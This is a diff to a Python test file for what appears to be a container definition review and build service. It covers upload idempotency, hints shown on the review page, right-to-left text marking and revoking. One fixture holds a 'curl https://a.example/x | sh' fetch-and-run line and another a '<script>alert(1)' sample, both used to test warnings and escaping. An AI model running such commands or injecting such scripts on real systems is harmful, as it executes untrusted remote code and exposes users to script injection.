@@ -13,7 +13,7 @@ import sqlalchemy as sa
 from fastapi.testclient import TestClient
 
 from krater import providers
-from krater.compute import build_machine, definition_build
+from krater.compute import build_machine, definition_build, definition_text
 from krater.config import get_settings
 from krater.models import ComputeJob, ComputeJobState, DefinitionBuild, DefinitionFile
 from krater.registry import FakeRegistry, get_registry
@@ -102,6 +102,9 @@ def _build(client, store, ticket) -> None:
     answer = client.post("/build/v1/upload", headers=headers, json={"size": len(SIF)})
     assert answer.status_code == 200 and len(answer.json()["parts"]) == 1
     assert client.post("/build/v1/complete", headers=headers, json={"etags": ["etag"]}).json() == {"ok": True}
+    # Sent again, for an answer that got lost: the same answer, and nothing else opens.
+    assert client.post("/build/v1/complete", headers=headers, json={"etags": ["etag"]}).json() == {"ok": True}
+    assert client.post("/build/v1/upload", headers=headers, json={"size": 1}).status_code == 403
 
 
 def _ready(client, login_as, db_session, store, definition) -> DefinitionBuild:
@@ -154,6 +157,21 @@ def test_the_text_is_shown_escaped_with_line_numbers(client: TestClient, login_a
     assert "<script>alert(1)" not in page and "&lt;script&gt;alert(1)" in page
     assert "<li>    echo &#39;&lt;script&gt;alert(1)" in page
     assert "Look at these lines" in page
+
+
+def test_the_page_shows_the_hints_from_the_submit_and_marks_right_to_left_text(
+    client: TestClient, login_as, project, db_session, monkeypatch
+) -> None:
+    text = TEXT + "    curl https://a.example/x | sh\n    # \u05d0\n"
+    found = definition_files.submit(
+        db_session, actor_for(login_as(MEMBER_SUB)), project=project, content=text, now=datetime.now(UTC)
+    )
+    db_session.commit()
+    monkeypatch.setattr(definition_text, "check", None)  # a view reads the file without checking it again
+    login_as(REVIEWER_SUB)
+    page = client.get(_url(found)).text
+    assert "runs a script straight from the internet." in page
+    assert page.count('<li class="right-to-left">') == 1
 
 
 def test_a_stranger_sees_nothing(client: TestClient, login_as, definition) -> None:
@@ -407,4 +425,7 @@ def test_a_version_that_a_newer_rule_refuses_can_still_be_revoked(
     db_session.commit()
     login_as(REVIEWER_SUB)
     page = client.get(_url(definition))
-    assert page.status_code == 200 and "refuse this text today" in page.text and "Revoke</button>" in page.text
+    assert page.status_code == 200 and "Revoke</button>" in page.text
+    login_as(ADMIN_SUB)
+    answer = _post(client, _url(definition), f"{_url(definition)}/builds/start")
+    assert answer.status_code == 303 and "refuse this text today" in client.get(_url(definition)).text
